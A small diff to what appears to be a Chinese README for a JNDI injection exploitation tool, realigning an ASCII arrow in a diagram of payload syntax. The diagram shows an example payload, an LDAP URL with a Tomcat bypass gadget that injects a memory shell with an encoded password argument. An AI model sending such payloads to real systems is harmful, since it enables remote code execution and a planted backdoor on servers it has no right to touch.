@@ -3,7 +3,7 @@ JNDI injection payload 的**Gadget与Payload不区分大小写**。
 ```
 对于 JNDI injection payload 是这一处的说明 ----+ 
                                               |
-ldap://127.0.0.1:1389/TomcatBypass <-----+  /M-EX-MS-TSMSFromJMXS/shell/LXB3IDEyMzQ1Ng==
+ldap://127.0.0.1:1389/TomcatBypass <----------+  /M-EX-MS-TSMSFromJMXS/shell/LXB3IDEyMzQ1Ng==
 ```
 
 # 远程类加载
